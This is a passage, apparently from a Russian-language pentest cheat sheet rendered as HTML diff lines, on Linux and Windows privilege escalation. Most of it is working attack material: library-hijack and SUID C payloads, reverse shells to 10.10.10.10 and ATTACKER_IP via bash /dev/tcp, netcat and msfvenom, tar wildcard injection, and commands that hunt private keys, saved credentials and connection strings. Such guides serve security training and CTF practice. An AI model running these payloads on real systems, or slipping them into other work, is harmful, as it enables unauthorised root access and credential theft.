+</span><span id="__span-7-10"><a id="__codelineno-7-10" name="__codelineno-7-10" href="#__codelineno-7-10"></a><span class="w">    </span><span class="p">}</span>
+</span></code></pre></div></p>
+<p><div class="language-Bash highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>gcc<span class="w"> </span>-o<span class="w"> </span>/tmp/libcrypt.so.1<span class="w"> </span>-shared<span class="w"> </span>-fPIC<span class="w"> </span>/tmp/library_path.c
+</span></code></pre></div>
+Загрузив в <code>LD_LIBRARY_PATH</code> путь к нужному файлу, запускаем апач:</p>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a>sudo<span class="w"> </span><span class="nv">LD_LIBRARY_PATH</span><span class="o">=</span>/tmp<span class="w"> </span>apache2
+</span></code></pre></div>
+<p>Получаем root шелл.</p>
+<h4 id="cronjobs">Некорректная конфигурация cronjobs</h4>
+<p>Задачи из <code>cronjobs</code>, если они были сконфигурированы неверно, могут быть использованы для вызова неразрешенных бинарников из под root пользователя:</p>
+<ol>
+<li>В <code>/etc/ctontab</code> есть задача выполняемая из под root</li>
+</ol>
+<p><img alt="" src="/images/crontab.png" /></p>
+<p>Изменив содержание <code>overwrite.sh</code>, можно вызвать shell с suid правами:
+<div class="language-Bash highlight"><span class="filename">overwrite.sh</span><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="ch">#!/bin/bash</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a>cp<span class="w"> </span>/bin/bash<span class="w"> </span>/tmp/rootbash
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a>chmod<span class="w"> </span>+xs<span class="w"> </span>/tmp/rootbash
+</span></code></pre></div>
+либо открыть reverse shell:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a><span class="ch">#!/bin/bash</span>
+</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>bash<span class="w"> </span>-i<span class="w"> </span>&gt;<span class="p">&amp;</span><span class="w"> </span>/dev/tcp/10.10.10.10/4444<span class="w"> </span><span class="m">0</span>&gt;<span class="p">&amp;</span><span class="m">1</span>
+</span></code></pre></div>
+либо, все, что угодно, в зависимости от необходимости.</p>
+<h5 id="cronjobs-tar">cronjobs и tar *</h5>
+<p>Отдельный разговор про использование заданий с архиваторами которые запускаются с wildcard масками.
+К примеру у <code>tar</code> есть ключи (<code>--checkpoint</code>, <code>--checkpoint-action</code>) которые позволяют запустить произвольный бинарник, а так как наличие wildcard маски в скрипте, заставит его выполнить операцию над всеми файлами в указанном каталоге, эксплуатировать уязвимость не составит труда:</p>
+<p>Предположим, что в crontab tar вызывается из домашней директории следующим образом:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a><span class="nb">cd</span><span class="w"> </span>~
+</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>tar<span class="w"> </span>czf<span class="w"> </span>/tmp/backup.tar.gz<span class="w"> </span>*
+</span></code></pre></div>
+тогда для запуска payload:</p>
+<p>cоздадим payload <code>local_sh.sh</code> который запустит сеанс <code>sh</code> на локальном порту 4444:</p>
+<p><div class="language-Bash highlight"><span class="filename">local_sh.sh</span><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="c1">#Находясь в директории файлы из которой обрабатывает tar</span>
+</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="nb">echo</span><span class="w"> </span>-e<span class="w"> </span><span class="s1">'#!/bin/sh\n/bin/sh -i &gt;&amp; /dev/tcp/127.0.0.1/4444 0&gt;&amp;1'</span><span class="w"> </span>&gt;<span class="w"> </span>local_sh.sh
+</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>chmod<span class="w"> </span>+x<span class="w"> </span>local_sh.sh
+</span></code></pre></div>
+или
+<div class="language-Bash highlight"><span class="filename">fifo_shell.sh</span><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a><span class="c1">#Находясь в директории файлы из которой обрабатывает tar</span>
+</span><span id="__span-14-2"><a id="__codelineno-14-2" name="__codelineno-14-2" href="#__codelineno-14-2"></a><span class="nb">echo</span><span class="w"> </span><span class="s2">"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc 127.0.0.1 4444 &gt;/tmp/f"</span><span class="w"> </span>&gt;<span class="w"> </span>fifo_shell.sh
+</span><span id="__span-14-3"><a id="__codelineno-14-3" name="__codelineno-14-3" href="#__codelineno-14-3"></a>chmod<span class="w"> </span>+x<span class="w"> </span>fifo_shell.sh
+</span></code></pre></div></p>
+<p>создадим файлы которые <code>tar</code> обработает как ключи в команде:</p>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-15-1"><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a><span class="c1">#Находясь в директории файлы из которой обрабатывает tar</span>
+</span><span id="__span-15-2"><a id="__codelineno-15-2" name="__codelineno-15-2" href="#__codelineno-15-2"></a>touch<span class="w"> </span><span class="s2">"./--checkpoint=1"</span>
+</span><span id="__span-15-3"><a id="__codelineno-15-3" name="__codelineno-15-3" href="#__codelineno-15-3"></a>touch<span class="w"> </span><span class="s2">"~/--checkpoint-action=exec=sh local_sh.sh[fifo_shell.sh]"</span>
+</span></code></pre></div>
+<p>останется запустить <code>nc -lvnp 4444</code> и ждать выполнения задачи, а с ней и открытия root shell</p>
+<p>Подробное объяснение такой атаки <a href="https://www.helpnetsecurity.com/2014/06/27/exploiting-wildcards-on-linux/">здесь</a></p>
+<h4 id="suid-sgid">Некорректная раздача SUID SGID прав.</h4>
+<p>Оказавшись на целевой машине, хорошим делом будет поискать  в системе бинарники с SUID, SGID правами (пример для Debian based машин): 
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-16-1"><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a>find<span class="w"> </span>/<span class="w"> </span>-type<span class="w"> </span>f<span class="w"> </span>-a<span class="w"> </span><span class="se">\(</span><span class="w"> </span>-perm<span class="w"> </span>-u+s<span class="w"> </span>-o<span class="w"> </span>-perm<span class="w"> </span>-g+s<span class="w"> </span><span class="se">\)</span><span class="w"> </span>-exec<span class="w"> </span>ls<span class="w"> </span>-l<span class="w"> </span><span class="o">{}</span><span class="w"> </span><span class="se">\;</span><span class="w"> </span><span class="m">2</span>&gt;<span class="w"> </span>/dev/null
+</span></code></pre></div>
+далее, возможны следующие шаги: </p>
+<ol>
+<li>
+<p>пользуясь <a href="https://gtfobins.github.io/">GTFOBins</a> получить информацию о том как эскалировать привилегии у таких бинарников;</p>
+</li>
+<li>
+<p>гуглить или искать на <a href="https://www.exploit-db.com">Exploit-DB</a> известные уязвимости по типу Local (Local Privilege Escalation);</p>
+</li>
+<li>
+<p>если бинарник с SUID/GUID правами использует в своей работе <a href="https://tldp.org/HOWTO/Program-Library-HOWTO/shared-libraries.html">shared objects</a> которые принадлежат локальному пользователю, можно подменить такие библиотеки на payload который выполнит нужное действие. Найти используемые библиотеки бинарника можно через <code>strace</code>. Подходящий (имеющий rw права) объект можно подменить, к примеру, на такой код:
+<div class="language-C highlight"><span class="filename">payload.c</span><pre><span></span><code><span id="__span-17-1"><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdio.h&gt;</span>
+</span><span id="__span-17-2"><a id="__codelineno-17-2" name="__codelineno-17-2" href="#__codelineno-17-2"></a><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdlib.h&gt;</span>
+</span><span id="__span-17-3"><a id="__codelineno-17-3" name="__codelineno-17-3" href="#__codelineno-17-3"></a><span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">inject</span><span class="p">()</span><span class="w"> </span><span class="n">attribute</span><span class="p">((</span><span class="n">constructor</span><span class="p">));</span>
+</span><span id="__span-17-4"><a id="__codelineno-17-4" name="__codelineno-17-4" href="#__codelineno-17-4"></a><span class="kt">void</span><span class="w"> </span><span class="nf">inject</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-17-5"><a id="__codelineno-17-5" name="__codelineno-17-5" href="#__codelineno-17-5"></a><span class="w">    </span><span class="n">setuid</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-17-6"><a id="__codelineno-17-6" name="__codelineno-17-6" href="#__codelineno-17-6"></a><span class="w">    </span><span class="n">system</span><span class="p">(</span><span class="s">"/bin/bash -p"</span><span class="p">);</span>
+</span><span id="__span-17-7"><a id="__codelineno-17-7" name="__codelineno-17-7" href="#__codelineno-17-7"></a><span class="p">}</span>
+</span></code></pre></div>
+далее код компилируется и помещается в директорию с shared object-ом:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-18-1"><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a>gcc<span class="w"> </span>-shared<span class="w"> </span>-fPIC<span class="w"> </span>-o<span class="w"> </span>/path/to/shared/lib/shared_lib.so<span class="w"> </span>~/payload.c
+</span></code></pre></div>
+после чего запускаем бинарник -&gt; получаем root shell</p>
+</li>
+<li>
+<p>Если бинарник с SUID/GUID использует в своей работе вызовы других приложений к которым указаны не абсолютные пути, можно подменить такие приложения на нужный payload. 
+Использование <code>strings</code> может быть полезно для получения информации о вызовах сторонних приложений:
+<img alt="" src="/images/strings.jpg" /><br />
+в процессе работы, бинарник с SUID правами suid-env вызывает некий <code>service</code>. Он вызывается без абсолютного пути, следовательно его можно подменить:
+<div class="language-C highlight"><span class="filename">service.c</span><pre><span></span><code><span id="__span-19-1"><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a><span class="kt">int</span><span class="w"> </span><span class="nf">main</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-19-2"><a id="__codelineno-19-2" name="__codelineno-19-2" href="#__codelineno-19-2"></a><span class="w">    </span><span class="n">setuid</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-19-3"><a id="__codelineno-19-3" name="__codelineno-19-3" href="#__codelineno-19-3"></a><span class="w">    </span><span class="n">system</span><span class="p">(</span><span class="s">"/bin/bash -p"</span><span class="p">);</span>
+</span><span id="__span-19-4"><a id="__codelineno-19-4" name="__codelineno-19-4" href="#__codelineno-19-4"></a><span class="p">}</span>
+</span></code></pre></div>
+компилируем:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-20-1"><a id="__codelineno-20-1" name="__codelineno-20-1" href="#__codelineno-20-1"></a>gcc<span class="w"> </span>-o<span class="w"> </span>service<span class="w"> </span>~/service.c
+</span></code></pre></div>
+Добавляем в PATH текущий путь и открываем бинарник:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-21-1"><a id="__codelineno-21-1" name="__codelineno-21-1" href="#__codelineno-21-1"></a><span class="nv">PATH</span><span class="o">=</span>.:<span class="nv">$PATH</span><span class="w"> </span>/usr/local/bin/suid-env
+</span></code></pre></div></p>
+</li>
+</ol>
+<h5 id="capabilities">Capabilities</h5>
+<p>Отдельно следует упомянуть <a href="http://man.he.net/?topic=capabilities&amp;section=all">capabilities</a> - возможность более гранулярной раздачи прав на файлы в отличии от привычной модели основанной на привилегированном/непривилегированном пользователе.</p>
+<p>В части касающейся эскалации привилегий, будут интересны те бинарники у которых выставлен capability флаг <strong>CAP_SETUID</strong> который представляет из себя фактически SUID бит, однако не отображается как таковой через тот же <code>ls</code>.</p>
+<p>Для поиска бинарников с установленными capabilities флагами можно воспользоваться следующей командой:
+<div class="language-Bash highlight"><span class="filename">Поиск бинарников с capability флагами</span><pre><span></span><code><span id="__span-22-1"><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a>getcap<span class="w"> </span>-r<span class="w"> </span>/<span class="w"> </span><span class="m">2</span>&gt;<span class="w"> </span>/dev/null
+</span></code></pre></div></p>
+<p>далее, по аналогии с SUID/SGID - идём на  <a href="https://gtfobins.github.io/">GTFOBins</a>, а дальше понятно.</p>
+<h4 id="history-config">Исследование history, config и прочих файлов.</h4>
+<p>Исследований истории введенных команд и различных конфигурационных файлов может быть полезно, порой там можно найти ценную информацию включая credentials. </p>
+<p>Также имеют место быть случаи, когда беспечные пользователи могут сбэкапить private keys в директории с некорреткными правами, следовательно полезно поискать файлы ключей в системе, например так:
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-23-1"><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a>find<span class="w"> </span>/.ssh<span class="w"> </span>-type<span class="w"> </span>f<span class="w"> </span>-exec<span class="w"> </span>grep<span class="w"> </span>-q<span class="w"> </span>PRIVATE<span class="w"> </span><span class="s1">'{}'</span><span class="w"> </span><span class="se">\;</span><span class="w"> </span>-print<span class="w">  </span><span class="m">2</span>&gt;/dev/null
+</span></code></pre></div></p>
+<h4 id="nfs-no_root_squash">NFS и no_root_squash</h4>
+<p>В NFS шарах по умолчанию у файлов которые загружают пользователи из под root, автоматически меняется владелец на nfsnobody.
+Однако, если nfs шара установлена директива <code>no_root_squash</code> - такого не происходит.</p>
+<blockquote>
+<p>Настройки NFS, в том числе установленные директивы, доступны всем пользователями в файле <code>/etc/exports</code> </p>
+</blockquote>
+<p>Можно на своей машине создать payload в <code>msfvenom</code> или просто скопировать <code>/bin/sh</code> на который установить SUID права (<code>chmod +xs</code>), а потом залить его на шару, однако такой метод не всегда будет работать из-за возможного несоответсвия библиотек на машинах. </p>
+<p>Считаю, что оптимальным вариантом является использование бинарника который запускает shell. :</p>
+<p><div class="language-C highlight"><span class="filename">s_bash.c</span><pre><span></span><code><span id="__span-24-1"><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a><span class="cm">/* находимся в шаре с директивой no_root_squash </span>
+</span><span id="__span-24-2"><a id="__codelineno-24-2" name="__codelineno-24-2" href="#__codelineno-24-2"></a><span class="cm">под root*/</span>
+</span><span id="__span-24-3"><a id="__codelineno-24-3" name="__codelineno-24-3" href="#__codelineno-24-3"></a><span class="kt">int</span><span class="w"> </span><span class="nf">main</span><span class="p">()</span>
+</span><span id="__span-24-4"><a id="__codelineno-24-4" name="__codelineno-24-4" href="#__codelineno-24-4"></a><span class="p">{</span>
+</span><span id="__span-24-5"><a id="__codelineno-24-5" name="__codelineno-24-5" href="#__codelineno-24-5"></a><span class="w">    </span><span class="n">setuid</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-24-6"><a id="__codelineno-24-6" name="__codelineno-24-6" href="#__codelineno-24-6"></a><span class="w">    </span><span class="n">setgid</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-24-7"><a id="__codelineno-24-7" name="__codelineno-24-7" href="#__codelineno-24-7"></a><span class="w">    </span><span class="n">system</span><span class="p">(</span><span class="o">/</span><span class="n">bin</span><span class="o">/</span><span class="n">bash</span><span class="p">);</span>
+</span><span id="__span-24-8"><a id="__codelineno-24-8" name="__codelineno-24-8" href="#__codelineno-24-8"></a><span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+</span><span id="__span-24-9"><a id="__codelineno-24-9" name="__codelineno-24-9" href="#__codelineno-24-9"></a><span class="p">}</span>
+</span></code></pre></div>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-25-1"><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a><span class="c1"># находимся в шаре с директивой no_root_squash</span>
+</span><span id="__span-25-2"><a id="__codelineno-25-2" name="__codelineno-25-2" href="#__codelineno-25-2"></a><span class="c1"># под root</span>
+</span><span id="__span-25-3"><a id="__codelineno-25-3" name="__codelineno-25-3" href="#__codelineno-25-3"></a>gcc<span class="w"> </span>s_bash.c<span class="w"> </span>-o<span class="w"> </span>suid-bash<span class="w"> </span>-w
+</span><span id="__span-25-4"><a id="__codelineno-25-4" name="__codelineno-25-4" href="#__codelineno-25-4"></a>chmod<span class="w"> </span>+s<span class="w"> </span>suid-bash
+</span></code></pre></div></p>
+<h4 id="kernel-exploits">Kernel Exploits</h4>
+<p>Есть смысл проверить существуют ли известные уязвимости для текущей версии ядра. Это можно сделать как в ручную, через <code>uname -r</code> с дальнейшим гуглением или поиском на exploit-DB, так и через удобный скрипт на perl - <a href="https://github.com/jondonas/linux-exploit-suggester-2">Linux-exploit-suggester2</a></p>
+<p>Если система запущена на древнем ядре, есть шанс на получение root shell, через какой-нибудь условный <a href="https://dirtycow.ninja/">Dirty COW</a> эксплойт</p>
+<div class="admonition danger">
+<p class="admonition-title">Помни!</p>
+<p>Перед запуском kernel exploit убедись в том, что ты понимаешь то как работает эксплойт и что он делает. 
+<strong>Некоторые эксплойты могут нанести непоправимый вред системе!!!</strong><br />
+Если для CTF это не сильно важно, то при работе в продакшне нужно быть четырежды внимательным и не запускать абы что.</p>
+</div>
+<h4 id="privesc">Скрипты для поиска возможностей Privesc</h4>
+<p>Дабы не искать вручную все перечисленные возможности эскалации прав, имеются популярные скрипты которые автоматизируют поиск и выводят подбробный отчёт о потенциальных возможностях эскалации прав:</p>
+<ul>
+<li><a href="https://github.com/rebootuser/LinEnum/blob/master/LinEnum.sh">LinEnum</a></li>
+<li><a href="https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS">LinPEAS</a></li>
+<li><a href="https://github.com/diego-treitos/linux-smart-enumeration">lse</a></li>
+<li><a href="https://github.com/mzet-/linux-exploit-suggester">LES (Linux Exploit Suggester)</a></li>
+<li><a href="https://github.com/linted/linuxprivchecker">Linux Priv Checker</a></li>
+</ul>
+<hr />
+<h2 id="windows">Эскалация привилегий в Windows</h2>
+<h3 id="_2">Сбор сведений среди хранимой информации</h3>
+<p>В процессе работы, сведения, включая логины/пароли и прочие полезные данные, могут сохранятся в конфигурационных файлах, реестре, файлах с историей ввода команд.</p>
+<h4 id="windows_1">Конфигурация автоматической установки Windows</h4>
+<p>В процессе массового развертывания образа ОС на различных машинах через Windows Deployment Server, могут быть найдены конфигурационные файлы содержащие в себе логины/пароли учетных записей с административными правами:</p>
+<ul>
+<li><code>C:\Unattend.xml</code></li>
+<li><code>C:\Windows\Panther\Unattend.xml</code></li>
+<li><code>C:\Windows\Panther\Unattend\Unattend.xml</code></li>
+<li><code>C:\Windows\system32\sysprep.inf</code></li>
+<li><code>C:\Windows\system32\sysprep\sysprep.xml</code></li>
+</ul>
+<h4 id="powershell">История Powershell</h4>
+<p>Не менее полезным является изучение истории ввода Powershell:</p>
+<div class="language-text highlight"><span class="filename">CMD</span><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a>type %userprofile%\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt`
+</span></code></pre></div>
+<div class="language-text highlight"><span class="filename">Powershell</span><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a>cat $Env:userprofile\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt`
+</span></code></pre></div>
+<h4 id="_3">Сохранённые логины/пароли</h4>
+<p>Windows позволяет использовать и сохранять логины/пароли различных пользователей. Утилита <code>cmdkey /list</code> отобразит такие сведения. Не смотря на то, что пароли увидеть таким образом, понятно дело, нельзя, можно попробовать запустисть что-нибудь с сохранёнными логинами/паролями:
+<div class="language-text highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a>runas /savecred /user:admin cmd.exe
+</span></code></pre></div></p>
+<h4 id="iis">Конфигурация IIS</h4>
+<p>Microsoft IIS Server сохраняет конфигурационые сведения в файлах <code>web.config</code>. Там могут быть сведения о БД, паролях, механизмах и способах подключения/авторизации. Для быстрого поиска информации можно использовать <code>findstr</code>:
+<div class="language-text highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a>type C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\web.config | findstr connectionString
+</span><span id="__span-29-2"><a id="__codelineno-29-2" name="__codelineno-29-2" href="#__codelineno-29-2"></a>type C:\inetpub\wwwroot\web.config | findstr connectionString
+</span></code></pre></div></p>
+<h4 id="_4">Получение информации из стороннего ПО.</h4>
+<p>Интересная информация может содержаться в файлах конфигураций и записях реестра различного ПО. На примере, putty, получим сведения о сессии "Proxy":</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a>reg query HKEY_CURRENT_USER\Software\SimonTatham\PuTTY\Sessions\ /f "Proxy" /s
+</span></code></pre></div>
+<h3 id="scheduler">Scheduler и уязвимые задачи</h3>
+<p>Планировщик задач может содержать в себе неверно сконфигурированные задачи, которые могут быть использованы для получения привилегированного доступа к системе. Такие задачи обычно позволяют заменить вызываемый ими бинарник. </p>
+<p>Для получения информации об информации по конкретной задаче <code>vuln_task</code> можно воспользоваться утилитой <code>schtasks</code>:</p>
+<p><div class="language-text highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a>schtask /query /tn /vulnerable_task /fo list /v
+</span></code></pre></div>
+Поле <strong>Task to run</strong> будет содержать в себе непосредственно запускаемый файл и в случае если есть возможность write прав на него, его можно подменить. </p>
+<blockquote>
+<p>Для получения информации о правах используется <code>icacls</code></p>
+</blockquote>
+<p>Представим, что задача вызывает некий батник (<code>C:\tasks\schtask.bat</code>), на редактирование которого у нас имеются права. Тогда:</p>
+<p><div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>echo c:\tools\nc64.exe -e cmd.exe ATTACKER_IP 4444 &gt; C:\tasks\schtask.bat
+</span></code></pre></div>
+останется только стартануть listener и ждать запуска выполнения задачи. Получим reverse shell с правами создателя задачи.</p>
+<h3 id="alwaysinstallelevated">AlwaysInstallElevated</h3>
+<p>msi пакеты в Windows, как правило запускаются с правами того пользователя который их запустил. Однако, имеется возможность запускать любой msi пакет любым пользователем с административными правами. Для этого, должны быть определены 2 значения в реестре:
+<div class="language-text highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a>HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer
+</span><span id="__span-33-2"><a id="__codelineno-33-2" name="__codelineno-33-2" href="#__codelineno-33-2"></a>HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer
+</span></code></pre></div>
+В таком случае, можно сгенерировать фальшивый msi пакет который фактически будет содержать в себе все, что угодно, например reverse shell:</p>
+<p><div class="language-bash highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/x64/shell_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span>ATTACKING_MACHINE_IP<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span>LOCAL_PORT<span class="w"> </span>-f<span class="w"> </span>msi<span class="w"> </span>-o<span class="w"> </span>malicious.msi
+</span></code></pre></div>
+останется только стартануть listener и ждать запуска инсталлера:</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a>C:\&gt; msiexec /quiet /qn /i C:\Windows\Temp\malicious.msi
+</span></code></pre></div>
+<p>Получим reverse shell с административными правами.</p>
+<h3 id="_5">Ошибки конфигурации сервисов</h3>
+<p>Так как каждый сервис связан с конкретным исполняемым файлом, возможность подмены исполняемого файла приведет к тому, что сервис запустит его из под своих прав.</p>
+<div class="admonition warning">
+<p class="admonition-title">Обрати внимание!</p>
+<p>Не каждый бинарник может быть запущен в качестве сервиса. Подходящий должен иметь реализацию функций взаимодействия с Service Control Manager (SCM) - процесса который управляет сервисами Windows.</p>
+</div>
+<p>Сведения о конкретном сервисе можно получить с помощью GUI приложения <code>services.msc</code>, CLI к SCM <code>sc.exe</code>, записей в ветке реестра <code>HKLM\SYSTEM\CurrentControlSet\Services</code>.</p>
+<h4 id="_6">Небезопасные права на исполняемые файлы сервисов</h4>
+<p>Предположим, что бинарник уязвимого сервиса доступен для редактирования:</p>
+<div class="language-text highlight"><span class="filename">Получаем сведения о сервисе Vuln_service</span><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a>C:\&gt; sc qc Vuln_service
+</span><span id="__span-36-2"><a id="__codelineno-36-2" name="__codelineno-36-2" href="#__codelineno-36-2"></a>[SC] QueryServiceConfig SUCCESS
+</span><span id="__span-36-3"><a id="__codelineno-36-3" name="__codelineno-36-3" href="#__codelineno-36-3"></a>
+</span><span id="__span-36-4"><a id="__codelineno-36-4" name="__codelineno-36-4" href="#__codelineno-36-4"></a>SERVICE_NAME: Vuln_service
+</span><span id="__span-36-5"><a id="__codelineno-36-5" name="__codelineno-36-5" href="#__codelineno-36-5"></a>        TYPE               : 10  WIN32_OWN_PROCESS
+</span><span id="__span-36-6"><a id="__codelineno-36-6" name="__codelineno-36-6" href="#__codelineno-36-6"></a>        START_TYPE         : 2   AUTO_START
+</span><span id="__span-36-7"><a id="__codelineno-36-7" name="__codelineno-36-7" href="#__codelineno-36-7"></a>        ERROR_CONTROL      : 0   IGNORE
+</span><span id="__span-36-8"><a id="__codelineno-36-8" name="__codelineno-36-8" href="#__codelineno-36-8"></a>        BINARY_PATH_NAME   : C:\PROGRA~2\SYSTEM~1\Vuln_service.exe
+</span><span id="__span-36-9"><a id="__codelineno-36-9" name="__codelineno-36-9" href="#__codelineno-36-9"></a>        LOAD_ORDER_GROUP   :
+</span><span id="__span-36-10"><a id="__codelineno-36-10" name="__codelineno-36-10" href="#__codelineno-36-10"></a>        TAG                : 0
+</span><span id="__span-36-11"><a id="__codelineno-36-11" name="__codelineno-36-11" href="#__codelineno-36-11"></a>        DISPLAY_NAME       : Test vulnerable Service
+</span><span id="__span-36-12"><a id="__codelineno-36-12" name="__codelineno-36-12" href="#__codelineno-36-12"></a>        DEPENDENCIES       :
+</span><span id="__span-36-13"><a id="__codelineno-36-13" name="__codelineno-36-13" href="#__codelineno-36-13"></a>        SERVICE_START_NAME : .\Dummy
+</span></code></pre></div>
+<p><div class="language-text highlight"><span class="filename">Получаем ACL исполняемого сервиса Vuln_service</span><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>C:\Users\unpriv_user&gt;icacls C:\PROGRA~2\SYSTEM~1\Vuln_service.exe  
+</span><span id="__span-37-2"><a id="__codelineno-37-2" name="__codelineno-37-2" href="#__codelineno-37-2"></a>C:\PROGRA~2\SYSTEM~1\Vuln_service.exe Everyone:(I)(M)  
+</span><span id="__span-37-3"><a id="__codelineno-37-3" name="__codelineno-37-3" href="#__codelineno-37-3"></a>                                      NT AUTHORITY\SYSTEM:(I)(F)  
+</span><span id="__span-37-4"><a id="__codelineno-37-4" name="__codelineno-37-4" href="#__codelineno-37-4"></a>                                      BUILTIN\Administrators:(I)(F)  
+</span><span id="__span-37-5"><a id="__codelineno-37-5" name="__codelineno-37-5" href="#__codelineno-37-5"></a>                                      BUILTIN\Users:(I)(RX)  
+</span><span id="__span-37-6"><a id="__codelineno-37-6" name="__codelineno-37-6" href="#__codelineno-37-6"></a>Successfully processed 1 files; Failed processing 0 files
+</span></code></pre></div>
+Everyone:(I)(M) - modify, значит с ним можно делать всё что угодно.</p>
+<p>С помощью msfvenom упакуем tcp reverse shell в исполняемый файл с возможностью запуска в качестве сервиса:</p>
+<div class="language-Bash highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/x64/shell_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span>ATTACKER_IP<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">9901</span><span class="w"> </span>-f<span class="w"> </span>exe-service<span class="w"> </span>-o<span class="w"> </span>rev_shell.exe
+</span></code></pre></div>
+<p>Далее передадим его на машину с Windows, подменим им нужный бинарь, зададим права, запустим listener:</p>
+<p><div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a># На машине атакующего
+</span><span id="__span-39-2"><a id="__codelineno-39-2" name="__codelineno-39-2" href="#__codelineno-39-2"></a>python3 -m http.server 8000
+</span><span id="__span-39-3"><a id="__codelineno-39-3" name="__codelineno-39-3" href="#__codelineno-39-3"></a>nc -lvтp 9901
